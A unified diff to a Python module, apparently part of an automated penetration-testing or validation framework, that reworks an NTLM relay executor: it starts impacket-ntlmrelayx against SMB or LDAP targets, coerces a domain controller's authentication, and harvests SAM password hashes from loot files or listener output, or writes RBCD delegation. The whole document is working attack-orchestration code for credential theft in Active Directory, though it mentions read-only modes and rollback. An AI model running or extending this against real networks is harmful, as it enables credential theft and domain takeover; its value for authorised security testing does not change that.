@@ -7,8 +7,8 @@ ntlmrelayx listener + coercion-trigger chain on the ADR-001
 * ``smb_sam`` (default) -- relay the coerced auth to a signing-off SMB target and
   dump its SAM:
       impacket-ntlmrelayx -t smb://<relay_target> -smb2support -l <lootdir>
-  poll for a SAM **loot file** (``<lootdir>/*_samhashes.sam``, via
-  :func:`predicates.file_present_nonempty`) -> terminal ``replication_dump``,
+  poll for complete SAM records in a **loot file** or the private listener
+  stream (with successful relay-auth and dump-start markers) -> terminal ``replication_dump``,
   **READ-ONLY** (no AD write, no rollback).
 
 * ``ldap_rbcd`` -- relay to LDAP and write RBCD on the target:
@@ -53,7 +53,6 @@ from pathlib import Path
 from typing import Any, Optional
 
 from ..recommend import ParamSpec, ParamValue, values
-from ..predicates import any_present
 from .. import proof
 from .. import netresolve
 from ._reveal_common import dump_hashes
@@ -133,8 +132,15 @@ def external_dispatch_predicate(endpoint):
 
 # ---- UNVERIFIED output / artifact markers (see module docstring) --------------
 _RE_AUTH_LANDED = re.compile(
-    r"(Authenticating against (?:ldap|smb)://|SMBD-Thread[^\n]*: (?:Received )?Connection from)",
+    r"(Authenticating against (?:ldap|smb)://|"
+    r"Authenticating connection from [^\r\n]+ against (?:ldap|smb)://|"
+    r"SMBD-Thread[^\n]*: (?:Received )?Connection from)",
     re.I)
+_RE_RELAY_AUTH_FAILED = re.compile(
+    r"Authenticating[^\r\n]+(?:ldap|smb)://[^\r\n]+\bFAILED\b", re.I)
+_RE_RELAY_AUTH_SUCCEEDED = re.compile(
+    r"Authenticating[^\r\n]+smb://[^\r\n]+\bSUCCEED\b", re.I)
+_RE_SAM_DUMP_STARTED = re.compile(r"Dumping (?:local )?SAM hashes", re.I)
 # Incomplete progress signals cannot establish a relayed session or a negative.
 _RE_PARTIAL_SIGNAL = re.compile(
     r"(Authenticating|SMBD-Thread|Dumping SAM|Delegation rights|"
@@ -159,14 +165,6 @@ def _short_name(host: str) -> str:
     return (host or "").split(".", 1)[0]
 
 
-def _loot_present(lootdir: Path) -> bool:
-    """Positive artifact predicate: a non-empty SAM loot file exists in ``lootdir``."""
-    try:
-        return any_present(str(p) for p in lootdir.glob("*samhashes*"))
-    except OSError:
-        return False
-
-
 class NTLMRelayExecutor(ValidationExecutor):
     recovers_credentials = True
     technique = "NTLM-RELAY"
@@ -175,7 +173,8 @@ class NTLMRelayExecutor(ValidationExecutor):
     mutating = False                     # smb_sam read-only; ldap_rbcd sets mutation.applied
     verified_recipe = False   # recipe-known-not-run (#66146 C2)
     recipe_ref = ("#66146 C2 NTLM-RELAY = ntlmrelayx listener + coercion -> relay; "
-                  "smb_sam: -t smb:// -l <loot> -> SAM dump (replication_dump, read); "
+                  "smb_sam: -t smb:// -l <loot> -> complete SAM records from "
+                  "loot or private listener output (replication_dump, read); "
                   "ldap_rbcd: -t ldap:// --delegate-access -> RBCD write (rbcd_access, "
                   "MUTATING -> verified flush rollback) (recipe-known, NOT lab-proven)")
 
@@ -254,7 +253,8 @@ class NTLMRelayExecutor(ValidationExecutor):
         return [
             f"start ntlmrelayx -t smb://{relay} -l <lootdir> on {listener}",
             f"coerce ({v['method']}) {v['victim_dc']} -> {listener}",
-            "poll <lootdir> for *_samhashes.sam (replication_dump; read-only, no rollback)",
+            "poll for SAM loot file or complete private listener SAM records "
+            "(replication_dump; read-only, no rollback)",
             "stop listener",
         ]
 
@@ -353,16 +353,30 @@ class NTLMRelayExecutor(ValidationExecutor):
         record("start_listener", listener_argv, None, True,
                note=f"{mode} listener on {listener_host or '<local>'}")
 
-        def capture_sam():
+        def capture_sam(listener_output=""):
+            found = False
+
+            def remember(reveal):
+                local = SecretReveal(
+                    reveal.technique, reveal.kind, reveal.principal, reveal.value,
+                    auth_scope="local", auth_host=relay_target)
+                if local not in artifact["_reveal"]:
+                    artifact["_reveal"].append(local)
+
             for loot_file in sorted(lootdir.glob("*samhashes*")):
                 try:
                     loot = loot_file.read_text(encoding="utf-8")
                 except (OSError, UnicodeError):
                     continue
                 for reveal in dump_hashes(self.technique, loot):
-                    if reveal not in artifact["_reveal"]:
-                        artifact["_reveal"].append(reveal)
-            return _loot_present(lootdir)
+                    remember(reveal)
+                    found = True
+            if (_RE_RELAY_AUTH_SUCCEEDED.search(listener_output)
+                    and _RE_SAM_DUMP_STARTED.search(listener_output)):
+                for reveal in dump_hashes(self.technique, listener_output):
+                    remember(reveal)
+                    found = True
+            return found
 
         # 2) fire the coercion trigger (synchronous) to feed the listener.
         try:
@@ -376,7 +390,7 @@ class NTLMRelayExecutor(ValidationExecutor):
             if mode == "ldap_rbcd":
                 success = lambda out: bool(_RE_RELAY_RBCD_OK.search(out))
             else:
-                success = lambda _out: capture_sam()
+                success = capture_sam
             output, captured = poll_for_capture(
                 ctx.proc_manager, handle, success=success,
                 interval_s=cfg.poll_interval_s, timeout_s=cfg.tool_timeout_s)
@@ -385,16 +399,15 @@ class NTLMRelayExecutor(ValidationExecutor):
                 capture_sam()
             final_out = ctx.proc_manager.stop(handle)
 
-        if mode == "smb_sam":
-            capture_sam()
-
         output = output + "\n" + final_out  # runtime only; never serialized
         captured = captured or (bool(_RE_RELAY_RBCD_OK.search(output))
-                                if mode == "ldap_rbcd" else _loot_present(lootdir))
+                                if mode == "ldap_rbcd" else capture_sam(output))
         if not fired:
             classification = "coerce_not_fired"
         elif captured:
             classification = "action_succeeded"
+        elif _RE_RELAY_AUTH_FAILED.search(output):
+            classification = "relay_auth_failed"
         elif _RE_AUTH_LANDED.search(output):
             classification = "action_denied"
         elif _RE_PARTIAL_SIGNAL.search(output):
@@ -409,9 +422,9 @@ class NTLMRelayExecutor(ValidationExecutor):
                                           steps, errors, gate, mutation, record,
                                           classification)
 
-        # smb_sam: the SAM loot file is the proof (read-only, no rollback).
+        # smb_sam: complete SAM records are the proof (read-only, no rollback).
         record("sam_loot", listener_argv, RunResult(returncode=None), captured,
-               note="SAM loot file present" if captured else "no SAM loot captured")
+               note="complete SAM records recovered" if captured else "no SAM records recovered")
         terminal_fact = self._terminal_fact(cfg, relay_target, mode, classification)
         return finish_artifact(steps, gate, mutation, terminal_fact,
                               classification == "action_succeeded", errors)
@@ -424,8 +437,9 @@ class NTLMRelayExecutor(ValidationExecutor):
             "coerce_not_fired": "coercion trigger timed out or failed to run",
             "no_auth_landed": "no relayed session observed within the poll window (inconclusive)",
             "action_denied": "relayed session observed but the requested action did not succeed",
+            "relay_auth_failed": "authentication reached the relay target but was rejected",
             "action_succeeded": "RBCD write observed" if mode == "ldap_rbcd"
-                                else "SAM loot file present (read-only)",
+                                else "complete SAM records recovered (read-only)",
             "inconclusive": "partial listener signal without a confirmed outcome (inconclusive)",
         }
         return proof.build_terminal_fact(
